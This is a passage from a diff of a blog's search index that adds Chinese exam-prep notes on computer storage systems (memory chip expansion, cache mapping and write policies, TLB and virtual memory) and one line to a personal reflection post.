+</tr>
+<tr>
+<td>RAID 3</td>
+<td>位交叉奇偶校验</td>
+<td>—</td>
+</tr>
+<tr>
+<td>RAID 4</td>
+<td>块交叉奇偶校验</td>
+<td>—</td>
+</tr>
+<tr>
+<td>RAID 5</td>
+<td>分布式奇偶校验（无独立校验盘）</td>
+<td>口述称”无独立校验”</td>
+</tr>
+</tbody></table>
+<h1 id="存储系统-下"><a href="#存储系统-下" class="headerlink" title="存储系统_下"></a>存储系统_下</h1><h2 id="一、CPU↔主存"><a href="#一、CPU↔主存" class="headerlink" title="一、CPU↔主存"></a>一、CPU↔主存</h2><ul>
+<li>CPU 通过 <strong>MAR（主存地址寄存器）</strong> 经地址总线把地址送到主存。</li>
+<li>CPU 通过 <strong>MDR（主存数据寄存器）</strong> 经数据总线与主存交换数据。</li>
+<li>由此引出问题：单个存储芯片无法满足存储容量与位宽需求，因此需要扩展。</li>
+</ul>
+<h3 id="1-1-存储芯片的扩展"><a href="#1-1-存储芯片的扩展" class="headerlink" title="1.1 存储芯片的扩展"></a>1.1 存储芯片的扩展</h3><p>三种扩展方式对比：</p>
+<table>
+<thead>
+<tr>
+<th>扩展方式</th>
+<th>目的</th>
+<th>数据线</th>
+<th>地址线</th>
+<th>典型例子</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>位扩展</td>
+<td>增加数据位宽</td>
+<td>并联</td>
+<td>串联</td>
+<td>8 片 16K×1 位 → 16K×8 位</td>
+</tr>
+<tr>
+<td>字扩展</td>
+<td>增加存储字数（容量）</td>
+<td>串联</td>
+<td>并联（配译码器）</td>
+<td>2 片 16K×8 位 → 32K×8 位</td>
+</tr>
+<tr>
+<td>同时扩展</td>
+<td>位宽与字数同时增加</td>
+<td>部分并联、部分串联</td>
+<td>部分并联、部分串联</td>
+<td>位扩展 + 字扩展组合</td>
+</tr>
+</tbody></table>
+<p>要点说明：</p>
+<ul>
+<li>位扩展：每片只负责 1 位数据，8 片并联后一次可传 8 位；各片地址线串联（共用同一地址）。</li>
+<li>字扩展：各片数据线串联（各占 8 位中的一段），地址线并联，由译码器选择当前访问哪一片。口述例子用 2-4 译码器（2 根地址线译出 4 种状态），可连接 4 片 16K×8 位芯片。</li>
+</ul>
+<h2 id="二、Cache-的引入"><a href="#二、Cache-的引入" class="headerlink" title="二、Cache 的引入"></a>二、Cache 的引入</h2><ul>
+<li>Cache 是高速缓冲存储器，通常集成在 CPU 内部。</li>
+<li>设计依据是程序访问的<strong>时间局部性</strong>与<strong>空间局部性</strong>：</li>
+</ul>
+<table>
+<thead>
+<tr>
+<th>局部性</th>
+<th>含义</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>时间局部性</td>
+<td>当前被访问的地址，在不久之后还会被再次访问</td>
+</tr>
+<tr>
+<td>空间局部性</td>
+<td>某个存储单元被访问后，其相邻的存储单元也会被访问</td>
+</tr>
+</tbody></table>
+<ul>
+<li>被访问的对象既可以是数据，也可以是指令。</li>
+<li>口述提到：程序转移率较高、访问分布较离散，因此 Cache 需要配合映射与替换策略工作。</li>
+</ul>
+<h3 id="2-1-CPU↔Cache"><a href="#2-1-CPU↔Cache" class="headerlink" title="2.1 CPU↔Cache"></a>2.1 CPU↔Cache</h3><ul>
+<li>Cache 与主存以”块”为单位交换数据，因此 Cache 也按块组织。</li>
+<li>术语约定：做题时 <strong>Cache 按”行”</strong> 说，<strong>主存按”块”</strong> 说；Cache 的一行对应主存的一块副本。</li>
+<li>访问流程：</li>
+</ul>
+<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">CPU 给出主存地址 M</span><br><span class="line">        ↓</span><br><span class="line">   M 是否在 Cache 中（是否命中）？</span><br><span class="line">   ├─ 命中 → 从 Cache 取出数据 → 送 CPU</span><br><span class="line">   └─ 未命中 → 从主存取该块写入 Cache 行</span><br><span class="line">                （Cache 已满 → 用替换算法换出一行）</span><br><span class="line">              → 再从 Cache 取出数据 → 送 CPU</span><br></pre></td></tr></table></figure>
+
+<h3 id="2-2命中率与平均访问时间"><a href="#2-2命中率与平均访问时间" class="headerlink" title="2.2命中率与平均访问时间"></a>2.2命中率与平均访问时间</h3><table>
+<thead>
+<tr>
+<th>量</th>
+<th>公式 &#x2F; 含义</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>命中率 H</td>
+<td>H &#x3D; Cache 命中次数 ÷（Cache 命中次数 + 访问主存次数）</td>
+</tr>
+<tr>
+<td>命中时耗时</td>
+<td>读 Cache 耗时 tc</td>
+</tr>
+<tr>
+<td>未命中时耗时</td>
+<td>主存块先送入 Cache，再送 CPU：tm + tc</td>
+</tr>
+<tr>
+<td>平均访问时间 Ta</td>
+<td>Ta &#x3D; H·tc + (1 − H)(tm + tc) &#x3D; tc + (1 − H)·tm</td>
+</tr>
+</tbody></table>
+<p><strong>直观理解</strong>：无论命中与否都要读一次 Cache（tc），区别只在于未命中时以 (1 − H) 的概率多走一次主存（tm）。</p>
+<h3 id="2-3Cache-的四个问题与映射方法分类"><a href="#2-3Cache-的四个问题与映射方法分类" class="headerlink" title="2.3Cache 的四个问题与映射方法分类"></a>2.3Cache 的四个问题与映射方法分类</h3><p>Cache 与主存交互涉及四个问题：</p>
+<ol>
+<li>数据查找</li>
+<li>地址映射（与数据查找合在一起）</li>
+<li>替换策略</li>
+<li>写入策略</li>
+</ol>
+<p>映射方法分三类：<strong>直接映射</strong>、<strong>全相联映射</strong>、<strong>组相联映射</strong>。</p>
+<h4 id="2-3-1-1-直接映射"><a href="#2-3-1-1-直接映射" class="headerlink" title="2.3.1.1 直接映射"></a>2.3.1.1 直接映射</h4><p><strong>映射规则与地址格式</strong></p>
+<ul>
+<li>映射规则：<strong>Cache 行号 &#x3D; 主存块号 mod Cache 总行数</strong>。</li>
+<li>例：Cache 共 4 行，则主存块 1、5 → Cache 第 1 行；2、6 → 第 2 行；3、7 → 第 3 行；4、8 → 第 4 行。</li>
+<li>地址结构：<strong>标记位（tag，高位） + Cache 行号（低位） + 块内地址</strong>，另配一位<strong>有效位</strong>。<ul>
+<li>取模相当于取主存块号的低几位 → 得到 Cache 行号；</li>
+<li>剩下的高位放入标记位，用来区分映射到同一行的不同主存块（如 1 与 5）；</li>
+<li>有效位为 1 表示该行内容有效。</li>
+</ul>
+</li>
+</ul>
+<p><strong>访问过程</strong></p>
+<ol>
+<li>根据 Cache 行号选定 Cache 行；</li>
+<li>取该行的标记位，与主存地址的高位（tag）比较；</li>
+<li>若有效位为 1 且标记位相等 → 命中，读取 Cache 中对应块内地址的内容；</li>
+<li>若未命中 → 从主存读出该块装入 Cache，置有效位为 1、更新标记位，再把数据送回 CPU。</li>
+</ol>
+<h4 id="2-3-1-2-全相联映射"><a href="#2-3-1-2-全相联映射" class="headerlink" title="2.3.1.2 全相联映射"></a>2.3.1.2 全相联映射</h4><ul>
+<li>映射规则：主存每一块可装入 Cache 的<strong>任意位置</strong>；适用于 Cache 行数较少的情形。</li>
+<li>优点：块冲突概率低、空间利用率高、命中率高。</li>
+<li>缺点：标记比较速度慢、实现成本高。</li>
+</ul>
+<table>
+<thead>
+<tr>
+<th>比较项</th>
+<th>直接映射</th>
+<th>全相联映射</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>比较器数量</td>
+<td>1 个</td>
+<td>每行 1 个，多个并联</td>
+</tr>
+<tr>
+<td>比较器位数</td>
+<td>等于标记位位数</td>
+<td>等于标记位位数</td>
+</tr>
+<tr>
+<td>成本</td>
+<td>低</td>
+<td>高（需在一个时钟周期内并行比较所有行）</td>
+</tr>
+</tbody></table>
+<p><strong>访问过程</strong>：不需要选定行，直接将主存地址高位（tag）与各行标记位并行比较；若某行有效位为 1 且标记位相等 → 命中，读该行内容；否则从主存读数据装入对应 Cache 行，置有效位为 1、更新标记位，再送回 CPU。</p>
+<h4 id="2-3-1-3-组相联映射"><a href="#2-3-1-3-组相联映射" class="headerlink" title="2.3.1.3 组相联映射"></a>2.3.1.3 组相联映射</h4><ul>
+<li>映射规则：<strong>组间直接映射，组内全相联映射</strong>。</li>
+<li>地址结构：<strong>标记位 + Cache 组号 + 块内地址</strong>（全相联映射则只有标记位 + 块内地址，没有组号&#x2F;行号）。</li>
+<li>每组有 R 行时，称为 <strong>R 路（k 路）组相联映射</strong>。</li>
+<li>R 越大 → 冲突概率越低，但成本越高。</li>
+</ul>
+<p><strong>访问过程</strong>：</p>
+<ol>
+<li>先选定 Cache 组；</li>
+<li>将组内各行的标记位与主存地址高位（tag）比较；</li>
+<li>若相等且有效位为 1 → 命中，读取对应内容；</li>
+<li>未命中 → 从主存读取数据装入对应 Cache 行，置有效位为 1、更新标记位，再读数据送 CPU。</li>
+</ol>
+<h4 id="2-3-1-4-三种映射的对比"><a href="#2-3-1-4-三种映射的对比" class="headerlink" title="2.3.1.4 三种映射的对比"></a>2.3.1.4 三种映射的对比</h4><p>在 Cache 容量与主存块大小固定时：</p>
+<table>
+<thead>
+<tr>
+<th>指标</th>
+<th>直接映射</th>
+<th>组相联映射</th>
+<th>全相联映射</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>命中率</td>
+<td>最低</td>
+<td>居中</td>
+<td>最高</td>
+</tr>
+<tr>
+<td>比较开销 &#x2F; 时间</td>
+<td>最小、最快</td>
+<td>居中</td>
+<td>最大、最慢</td>
+</tr>
+<tr>
+<td>标记位存储开销</td>
+<td>最少</td>
+<td>居中</td>
+<td>最多（标记位为整个高位地址）</td>
+</tr>
+</tbody></table>
+<h4 id="2-3-2-替换算法"><a href="#2-3-2-替换算法" class="headerlink" title="2.3.2 替换算法"></a>2.3.2 替换算法</h4><ul>
+<li>直接映射：新块直接覆盖旧块，<strong>不需要替换算法</strong>。</li>
+<li>全相联、组相联映射：Cache 满时需选择被替换的行，常用四种算法：</li>
+</ul>
+<table>
+<thead>
+<tr>
+<th>算法</th>
+<th>英文</th>
+<th>策略</th>
+<th>说明</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>随机替换</td>
+<td>RAND</td>
+<td>随机选一行替换</td>
+<td>命中率很低</td>
+</tr>
+<tr>
+<td>先进先出</td>
+<td>FIFO</td>
+<td>替换最先装入的行</td>
+<td>Cache 满时优先淘汰最早进入的块</td>
+</tr>
+<tr>
+<td>最近最少使用</td>
+<td>LRU</td>
+<td>替换最近最久未被访问的行</td>
+<td>基于局部性原理，最常用；可用计数器记录”多久没被访问”</td>
+</tr>
+<tr>
+<td>最不经常使用</td>
+<td>LFU</td>
+<td>替换一段时间内累计访问次数最少的行</td>
+<td>按访问次数多少决定</td>
+</tr>
+</tbody></table>
+<h4 id="2-3-3-Cache-一致性"><a href="#2-3-3-Cache-一致性" class="headerlink" title="2.3.3 Cache 一致性"></a>2.3.3 Cache 一致性</h4><p>Cache 与主存的内容并非时刻一致，对 Cache 写操作需用策略维护一致性。</p>
+<p><strong>写命中</strong>指 CPU 要写的地址所在块已在 Cache 中。</p>
+<table>
+<thead>
+<tr>
+<th>写策略</th>
+<th>做法</th>
+<th>优点</th>
+<th>缺点 &#x2F; 配套机制</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>全写法（Write-through）</td>
+<td>同时写 Cache 与主存</td>
+<td>主存内容始终最新</td>
+<td>每次写都访问主存，费时、降低性能；可在 Cache 与主存间加<strong>写缓冲</strong>缓解速度差异</td>
+</tr>
+<tr>
+<td>回写法（Write-back）</td>
+<td>只写 Cache，该块被替换出 Cache 时才写回主存</td>
+<td>减少主存访问次数（同一数据多次修改只写最后一次）</td>
+<td>可能数据不一致；引入<strong>修改位（脏位）</strong>：脏位&#x3D;1 表示被改过，替换时需写回主存；脏位&#x3D;0 无需写回</td>
+</tr>
+</tbody></table>
+<p><strong>写不命中：</strong></p>
+<table>
+<thead>
+<tr>
+<th>策略</th>
+<th>做法</th>
+<th>配合使用</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>写分配（Write-allocate）</td>
+<td>先将数据从主存调入 Cache，再在 Cache 中写</td>
+<td>与回写法配合（常用组合）</td>
+</tr>
+<tr>
+<td>非写分配（No-write-allocate）</td>
+<td>直接把数据写入主存</td>
+<td>与全写法配合</td>
+</tr>
+</tbody></table>
+<p>口述强调：写分配与回写法一起使用时，数据修改都在 Cache 中进行，最后再传回主存，逻辑统一，也是常用方案。</p>
+<h3 id="2-4-Cache-容量计算与例题"><a href="#2-4-Cache-容量计算与例题" class="headerlink" title="2.4 Cache 容量计算与例题"></a>2.4 Cache 容量计算与例题</h3><p><strong>Cache 总容量 &#x3D; （每行标记位 + 每行数据位 + 有效位等控制位）× Cache 总行数</strong></p>
+<p>例题：</p>
+<p>题设：存储地址空间 256MB，按字节编址；Cache 共 8 行，行长 64B。</p>
+<p><strong>（1）不考虑脏位与替换算法控制位，采用直接映射，求 Cache 总容量</strong></p>
+<table>
+<thead>
+<tr>
+<th>步骤</th>
+<th>计算</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>主存地址位数</td>
+<td>256MB &#x3D; 2^28 B → 28 位</td>
+</tr>
+<tr>
+<td>行内块地址（偏移）</td>
+<td>64B &#x3D; 2^6 B → 6 位</td>
+</tr>
+<tr>
+<td>Cache 行号（索引）</td>
+<td>8 行 &#x3D; 2^3 → 3 位</td>
+</tr>
+<tr>
+<td>标记位</td>
+<td>28 − 3 − 6 &#x3D; 19 位</td>
+</tr>
+<tr>
+<td>每行容量</td>
+<td>有效位 1 + 标记位 19 + 数据 64B（512 位）&#x3D; 532 位</td>
+</tr>
+<tr>
+<td>总容量</td>
+<td>532 × 8 &#x3D; 4256 位</td>
+</tr>
+</tbody></table>
+<p><strong>（2）直接映射，主存地址 3200，求对应 Cache 行号</strong></p>
+<table>
+<thead>
+<tr>
+<th>步骤</th>
+<th>计算</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>主存块号</td>
+<td>3200 ÷ 64 &#x3D; 50</td>
+</tr>
+<tr>
+<td>Cache 行号</td>
+<td>50 mod 8 &#x3D; 2 → 第 2 行</td>
+</tr>
+</tbody></table>
+<h2 id="三、虚拟存储器与页式虚拟存储器"><a href="#三、虚拟存储器与页式虚拟存储器" class="headerlink" title="三、虚拟存储器与页式虚拟存储器"></a>三、虚拟存储器与页式虚拟存储器</h2><ul>
+<li>虚拟存储器模仿 Cache 机制，把辅存的部分内容调入主存，处理的是主存与辅存之间的关系。</li>
+<li><strong>页式虚拟存储器</strong>：以页为单位。</li>
+<li>一般用<strong>回写法</strong>：主存访问延迟高，不能每次同步写主存（不能用全写法）。</li>
+<li>逻辑地址 &#x3D; <strong>逻辑页号（虚页号） + 页内地址</strong>。</li>
+<li>访问过程：<ul>
+<li>有效位为 1 → 该页已驻留主存 → 地址转换机构将虚拟地址转为物理地址；</li>
+<li>有效位为 0 → 该页不在主存（缺页异常）→ 调用缺页处理程序：从磁盘将该页调入空闲页框；若主存已满，先选择一页置换，再调入；最后读出数据。</li>
+</ul>
+</li>
+</ul>
+<h3 id="3-1-页表与快表-TLB"><a href="#3-1-页表与快表-TLB" class="headerlink" title="3.1 页表与快表 TLB"></a>3.1 页表与快表 TLB</h3><table>
+<thead>
+<tr>
+<th>概念</th>
+<th>说明</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>页表</td>
+<td>记录虚页到物理页框映射的表，放在主存中（慢表）</td>
+</tr>
+<tr>
+<td>快表 TLB</td>
+<td>页表的缓存，存放近期常用的页表项，CPU 访问更快；由 SRAM 构成</td>
+</tr>
+<tr>
+<td></td>
+<td></td>
+</tr>
+</tbody></table>
+<h3 id="3-2-TLB—Cache的组合访问流程"><a href="#3-2-TLB—Cache的组合访问流程" class="headerlink" title="3.2 TLB—Cache的组合访问流程"></a>3.2 TLB—Cache的组合访问流程</h3><p>CPU 先给出虚拟地址 VA，整体流程如下：</p>
+<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">CPU 给出虚拟地址 VA</span><br><span class="line">        ↓</span><br><span class="line">  页表项在 TLB 中？</span><br><span class="line">  ├─ 是 → VA 转为物理地址 PA → 查主存块是否在 Cache</span><br><span class="line">  │         ├─ 在 → 直接访问 Cache 取数据</span><br><span class="line">  │         └─ 不在（Cache 缺失）→ Cache 有空闲行？</span><br><span class="line">  │               ├─ 有 → 主存块送入 Cache，设置标记位与有效位，读数据</span><br><span class="line">  │               └─ 无 → 用 LRU 等替换算法换出一行，主存块送入 Cache，重设标记位与有效位，读数据</span><br><span class="line">  └─ 否（TLB 缺失）→ 访问主存中的页表</span><br><span class="line">            ├─ 页表项在主存 → 更新快表 TLB，VA 转为 PA，再按上面流程查 Cache</span><br><span class="line">            └─ 页不在主存（缺页）→ 主存有空闲页框？</span><br><span class="line">                  ├─ 有 → 从磁盘读一页到主存，更新 TLB</span><br><span class="line">                  └─ 无 → 换出一页，再从磁盘读一页到主存，更新 TLB</span><br></pre></td></tr></table></figure>
+
+<p><strong>层次关系判断</strong>：</p>
+<ul>
+<li>若在主存中都没有 → 一定不在 Cache 中（Cache 是主存的副本）；</li>
+<li>若在主存中有 → 可能在 Cache 中；</li>
+<li>TLB 中没有 → 可能在页表中有；</li>
+<li>页表中都没有 → 不在主存中。</li>
+</ul>
+<h3 id="3-3-段式与段页式虚拟存储器"><a href="#3-3-段式与段页式虚拟存储器" class="headerlink" title="3.3 段式与段页式虚拟存储器"></a>3.3 段式与段页式虚拟存储器</h3><table>
+<thead>
+<tr>
+<th>类型</th>
+<th>划分方式</th>
+<th>地址结构</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>页式</td>
+<td>按固定大小的页划分</td>
+<td>虚页号 + 页内地址</td>
+</tr>
+<tr>
+<td>段式</td>
+<td>按程序逻辑划分，各段长度不一</td>
+<td>段号 + 段内地址；段表项含段长、段首地址、有效位等</td>
+</tr>
+<tr>
+<td>段页式</td>
+<td>先按程序分段，再把每段划分为固定大小的页</td>
+<td>段号 + 段内页号 + 页内地址</td>
+</tr>
+</tbody></table>
+<p>段式比页式多出<strong>段长</strong>字段，用于界地址保护与越界检查；段页式是”分段 + 分页”的套娃结构。</p>
+<h3 id="3-4-虚拟存储器与-Cache-的比较"><a href="#3-4-虚拟存储器与-Cache-的比较" class="headerlink" title="3.4 虚拟存储器与 Cache 的比较"></a>3.4 虚拟存储器与 Cache 的比较</h3><p><strong>相同之处</strong></p>
+<ol>
+<li>都提高系统性能；</li>
+<li>都把数据划分为小信息块作为基本交换单位；</li>
+<li>都涉及映射、替换算法与更新策略；</li>
+<li>都基于局部性原理，采用快速缓存思想。</li>
+</ol>
+<p><strong>不同之处</strong></p>
+<table>
+<thead>
+<tr>
+<th>对比维度</th>
+<th>Cache</th>
+<th>虚拟存储器</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>解决的问题</td>
+<td>CPU 与主存之间的速度差异</td>
+<td>主存容量不足的问题</td>
+</tr>
+<tr>
+<td>实现方式</td>
+<td>完全由硬件实现，对所有程序员透明</td>
+<td>操作系统与硬件共同实现；对应用程序员透明，对操作系统开发者不透明</td>
+</tr>
+<tr>
+<td>不命中的代价</td>
+<td>访问主存，延迟增加数十倍</td>
+<td>缺页时访问磁盘，延迟可增加约 10 万倍</td>
+</tr>
+<tr>
+<td>访问通路</td>
+<td>CPU 可直接访问 Cache 和主存</td>
+<td>辅存与 CPU 之间无直接通路；缺页时需先把数据从辅存调入主存，CPU 才能访问</td>
+</tr>
+</tbody></table>
+<h2 id="四、整体知识地图"><a href="#四、整体知识地图" class="headerlink" title="四、整体知识地图"></a>四、整体知识地图</h2><figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">第三章 存储系统</span><br><span class="line">│</span><br><span class="line">├─ 总纲：两条主线</span><br><span class="line">│   ├─ 主线一：各存储器件 —— 每个器件由什么构成、怎么存、有什么缺陷</span><br><span class="line">│   └─ 主线二：层间管理策略 —— 层次之间用什么机制配合</span><br><span class="line">│</span><br><span class="line">├─ 一、存储器件（主线一）</span><br><span class="line">│   ├─ 半导体存储器</span><br><span class="line">│   │   ├─ SRAM（双稳态触发器）→ Cache：快、贵、集成度低、不刷新</span><br><span class="line">│   │   ├─ DRAM（栅极电容，有电荷=1）→ 主存：集成度高、便宜、容量大</span><br><span class="line">│   │   │   ├─ 三个固有问题 → 三条对策</span><br><span class="line">│   │   │   │   ├─ 破坏性读出 → 读后立即回写（再生）</span><br><span class="line">│   │   │   │   ├─ 电荷漏电   → 按行刷新（行/列缓冲 + 计数器）</span><br><span class="line">│   │   │   │   └─ 引脚过多   → 地址引脚复用（行地址、列地址分两次传）</span><br><span class="line">│   │   │   └─ 芯片实例：4×4×2 阵列、8 片 16M×8 拼 64 位总线</span><br><span class="line">│   │   ├─ ROM 家族：MROM → PROM → EPROM（紫外擦）→ EEPROM（电擦）→ 存 BIOS</span><br><span class="line">│   │   └─ Flash（由 EPROM 发展）：非易失、电擦除、读近 RAM、写很慢</span><br><span class="line">│   │       └─ SSD：页写 / 块擦 / 无机械部件 / 寿命有限 → 磨损均衡（动态、静态）</span><br><span class="line">│   └─ 磁表面存储器：磁盘</span><br><span class="line">│       ├─ 构造：盘片 → 记录面 → 磁道 → 扇区；同半径磁道叠成柱面</span><br><span class="line">│       ├─ 性能：容量（非格式化 &gt; 格式化）、道密度、位密度</span><br><span class="line">│       ├─ 响应时间 = 排队 + 控制 + 存取（寻道 + 旋转等待 + 传输）</span><br><span class="line">│       ├─ 地址：柱面号 + 盘面号 + 扇区号；读写为串行</span><br><span class="line">│       └─ RAID 0–5：无校验 / 镜像 / 海明 / 位交叉 / 块交叉 / 分布式校验</span><br><span class="line">│</span><br><span class="line">├─ 二、存储器组织（把芯片拼成主存）</span><br><span class="line">│   ├─ 性能指标：存储周期、存储带宽 = 存储字节数 ÷ 时间</span><br><span class="line">│   ├─ 芯片扩展</span><br><span class="line">│   │   ├─ 位扩展：数据线并联，地址线共用</span><br><span class="line">│   │   ├─ 字扩展：数据线分段串联，地址线经译码器选片</span><br><span class="line">│   │   └─ 同时扩展：两者组合</span><br><span class="line">│   └─ 多模块存储器（交叉编址）</span><br><span class="line">│       ├─ 动机：顺序编址是串行，交叉编址可重叠传输</span><br><span class="line">│       ├─ 轮流启动：总时间 = T + (m−1)τ</span><br><span class="line">│       └─ 同时启动：多模块并行读写</span><br><span class="line">│</span><br><span class="line">└─ 三、层间管理（主线二）</span><br><span class="line">    ├─ CPU ↔ 主存：MAR 送地址、MDR 传数据</span><br><span class="line">    ├─ CPU ↔ Cache：解决速度差</span><br><span class="line">    │   ├─ 依据：时间局部性 + 空间局部性</span><br><span class="line">    │   ├─ 结构：Cache 行 ↔ 主存块（按块交换）</span><br><span class="line">    │   ├─ 性能：H = 命中次数 ÷ 总访问次数；Ta = tc + (1−H)·tm</span><br><span class="line">    │   ├─ 四个问题：数据查找、地址映射、替换策略、写入策略</span><br><span class="line">    │   ├─ 映射</span><br><span class="line">    │   │   ├─ 直接映射：行号 = 块号 mod 行数；tag + 行号 + 块内地址</span><br><span class="line">    │   │   ├─ 全相联：任意行；tag + 块内地址；并行比较，成本高</span><br><span class="line">    │   │   └─ 组相联：组间直接 + 组内全相联；tag + 组号 + 块内地址；R 路</span><br><span class="line">    │   ├─ 替换：RAND / FIFO / LRU / LFU（直接映射无需替换算法）</span><br><span class="line">    │   ├─ 写策略</span><br><span class="line">    │   │   ├─ 写命中：全写（配写缓冲）/ 回写（配脏位）</span><br><span class="line">    │   │   └─ 写不命中：写分配（配回写）/ 非写分配（配全写）</span><br><span class="line">    │   └─ 容量：每行（标记 + 数据 + 控制位）× 总行数（例：532 × 8 = 4256 位）</span><br><span class="line">    └─ 主存 ↔ 辅存：虚拟存储器（解决容量不足）</span><br><span class="line">        ├─ 页式：逻辑地址 = 虚页号 + 页内地址；缺页则调入 / 置换</span><br><span class="line">        ├─ 页表（在主存）+ 快表 TLB（SRAM，缓存页表项）</span><br><span class="line">        ├─ 组合流程：VA → TLB →（页表）→ PA → Cache → 主存 → 磁盘</span><br><span class="line">        ├─ 段式 / 段页式：段号 + 段内页号 + 页内地址；段长用于越界保护</span><br><span class="line">        └─ 与 Cache 比较：同 4 点 / 异 4 点（问题、实现、缺失代价、访问通路）</span><br></pre></td></tr></table></figure>
+
+]]></content>
+      <categories>
+        <category>考研408</category>
+      </categories>
+      <tags>
+        <tag>计算机组成原理</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>认知的更新</title>
     <url>/2026/12/16/%E8%AE%A4%E7%9F%A5%E7%9A%84%E6%9B%B4%E6%96%B0/</url>
     <content><![CDATA[<h1 id="认知的更新"><a href="#认知的更新" class="headerlink" title="认知的更新"></a>认知的更新</h1><ul>
@@ -1771,6 +2507,8 @@
 <li><p>喜欢看新奇的角度，发散思维的，喜欢看有逻辑有框架的书</p>
 </li>
 <li><p>复盘太多-&gt;坏处：把复杂还在变化的事情压成结论-&gt;有效总结：具体，可修正的总结，能有下一步行动计划</p>
+</li>
+<li><p>归纳总结穿成线就可以，不需要有固定格式</p>
 </li>
 </ul>
 ]]></content>
